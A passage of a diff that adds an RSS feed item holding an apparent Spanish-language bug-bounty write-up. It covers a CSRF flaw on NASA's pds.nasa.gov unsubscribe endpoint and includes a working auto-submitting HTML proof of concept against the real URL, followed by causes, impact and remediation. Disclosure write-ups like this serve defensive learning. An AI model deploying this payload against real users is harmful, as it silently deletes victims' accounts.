+      <span>Copiar</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-html"><span class="hljs-meta">&lt;!DOCTYPE <span class="hljs-keyword">html</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">html</span> <span class="hljs-attr">lang</span>=<span class="hljs-string">&quot;es&quot;</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">head</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">meta</span> <span class="hljs-attr">charset</span>=<span class="hljs-string">&quot;UTF-8&quot;</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">meta</span> <span class="hljs-attr">name</span>=<span class="hljs-string">&quot;viewport&quot;</span> <span class="hljs-attr">content</span>=<span class="hljs-string">&quot;width=device-width, initial-scale=1.0&quot;</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">title</span>&gt;</span>PoC CSRF - NASA - wbossw<span class="hljs-tag">&lt;/<span class="hljs-name">title</span>&gt;</span>
+<span class="hljs-tag">&lt;/<span class="hljs-name">head</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">body</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">h1</span>&gt;</span>CSRF PoC - NASA - wbossw<span class="hljs-tag">&lt;/<span class="hljs-name">h1</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">form</span> <span class="hljs-attr">action</span>=<span class="hljs-string">&quot;https://pds.nasa.gov/datasearch/subscription-service/nu_unsubscribe_response.cfm&quot;</span> <span class="hljs-attr">method</span>=<span class="hljs-string">&quot;POST&quot;</span> <span class="hljs-attr">id</span>=<span class="hljs-string">&quot;csrfForm&quot;</span>&gt;</span>
+    <span class="hljs-tag">&lt;/<span class="hljs-name">form</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">script</span>&gt;</span><span class="language-javascript">
+        <span class="hljs-variable language_">document</span>.<span class="hljs-title function_">getElementById</span>(<span class="hljs-string">&#x27;csrfForm&#x27;</span>).<span class="hljs-title function_">submit</span>();
+    </span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>
+<span class="hljs-tag">&lt;/<span class="hljs-name">body</span>&gt;</span>
+<span class="hljs-tag">&lt;/<span class="hljs-name">html</span>&gt;</span>
+</code></pre>
+</div><h3 id="2-visitar-la-pagina-con-sesion-iniciada"><a class="heading-anchor" href="#2-visitar-la-pagina-con-sesion-iniciada" aria-hidden="true" tabindex="-1">#</a>2. Visitar la página con sesión iniciada</h3>
+<p>La víctima debe tener la sesión abierta en <code>pds.nasa.gov</code> y visitar la página mientras sigue autenticada. En cuanto se carga el documento, el formulario se envía solo; no hace falta ningún clic ni interacción adicional.</p>
+<h3 id="3-observar-el-resultado"><a class="heading-anchor" href="#3-observar-el-resultado" aria-hidden="true" tabindex="-1">#</a>3. Observar el resultado</h3>
+<p>El navegador incluye automáticamente la cookie de sesión en la petición <code>POST</code>. El servidor procesa la baja y la cuenta queda eliminada de forma permanente.</p>
+<p><strong>Comportamiento esperado:</strong> rechazar la petición si no incluye un token CSRF válido, si el origen no es legítimo o si el usuario no confirma la acción con su contraseña o mediante un paso adicional.</p>
+<p><strong>Comportamiento observado:</strong> la petición se acepta únicamente con la cookie de sesión, por lo que cualquier sitio externo puede desencadenar el borrado de la cuenta.</p>
+<h2 id="por-que-funciono"><a class="heading-anchor" href="#por-que-funciono" aria-hidden="true" tabindex="-1">#</a>¿Por qué funcionó?</h2>
+<ul>
+<li><strong>Sin token CSRF:</strong> la baja no estaba ligada a un token impredecible generado para la sesión del usuario.</li>
+<li><strong>Sin validación de origen:</strong> el servidor no comprobaba <code>Origin</code>, <code>Referer</code> ni ninguna otra señal de contexto.</li>
+<li><strong>Sin reautenticación:</strong> una acción destructiva e irreversible se ejecutaba con la sesión pasiva, sin pedir la contraseña ni confirmación explícita.</li>
+<li><strong>Cookie de sesión reenviada automáticamente:</strong> al ser un <code>POST</code> de formulario entre sitios, el navegador adjuntaba la cookie de <code>pds.nasa.gov</code> aunque la página maliciosa estuviera en otro dominio.</li>
+<li><strong>Acción permanente:</strong> la baja no requería un segundo paso por correo ni un periodo de gracia que permitiera recuperar la cuenta.</li>
+</ul>
+<h2 id="impacto"><a class="heading-anchor" href="#impacto" aria-hidden="true" tabindex="-1">#</a>Impacto</h2>
+<ul>
+<li><strong>Pérdida permanente de la cuenta</strong> y de las suscripciones o preferencias asociadas.</li>
+<li><strong>Denegación de servicio a nivel de usuario:</strong> la víctima pierde el acceso sin haber realizado ninguna acción consciente.</li>
+<li><strong>Manipulación de acciones sensibles:</strong> un enlace o una página aparentemente inocua puede ejecutar una operación destructiva en nombre del usuario.</li>
+<li><strong>Baja interactividad necesaria:</strong> solo se requiere que la víctima esté autenticada y visite la página maliciosa.</li>
+<li><strong>Confidencialidad e integridad del resto de la plataforma:</strong> no se expusieron datos ni se modificaron otros recursos.</li>
+</ul>
+<p>El programa clasificó el hallazgo como <strong>Baja (P4)</strong>, sin puntuación CVSS asignada.</p>
+<h2 id="remediacion"><a class="heading-anchor" href="#remediacion" aria-hidden="true" tabindex="-1">#</a>Remediación</h2>
+<ol>
+<li><strong>Token CSRF por sesión:</strong> incluir un token impredecible en el formulario de baja y validarlo en el servidor antes de procesar la petición.</li>
+<li><strong>Cookies <code>SameSite</code>:</strong> configurar la cookie de sesión como <code>SameSite=Lax</code> o <code>SameSite=Strict</code> como defensa en profundidad; <code>Lax</code> evita el envío en <code>POST</code> cruzados.</li>
+<li><strong>Validación de <code>Origin</code> y <code>Referer</code>:</strong> rechazar peticiones cuyo origen no sea el dominio legítimo de la aplicación.</li>
+<li><strong>Reautenticación para acciones destructivas:</strong> pedir la contraseña actual o una confirmación explícita antes de eliminar la cuenta.</li>
+<li><strong>Confirmación fuera de banda:</strong> enviar un correo con un enlace firmado y de corta duración para completar la baja, con un periodo de gracia si el diseño lo permite.</li>
+<li><strong>Registro y alertas:</strong> auditar las bajas de cuenta y avisar al usuario por correo cuando se inicie o complete el proceso.</li>
+</ol>
+<h2 id="lecciones-aprendidas"><a class="heading-anchor" href="#lecciones-aprendidas" aria-hidden="true" tabindex="-1">#</a>Lecciones aprendidas</h2>
+<p>Un CSRF en una acción destructiva es especialmente peligroso porque no necesita robar credenciales: le basta con que la víctima siga teniendo la sesión abierta. La protección debe combinar token anti-CSRF, cookies <code>SameSite</code>, validación de origen y, en operaciones irreversibles como borrar una cuenta, una confirmación explícita o reautenticación. Si la baja puede ejecutarse con un simple formulario automático, cualquier página visitada por un usuario autenticado se convierte en un botón de autodestrucción.</p>
+<blockquote>
+<p>&quot;I am proud to be able to say the following sentence. I have found a security flaw at NASA, we will see you soon wbossw.&quot;</p>
+</blockquote>
+]]></content:encoded>
+    </item>
+  </channel>
+</rss>
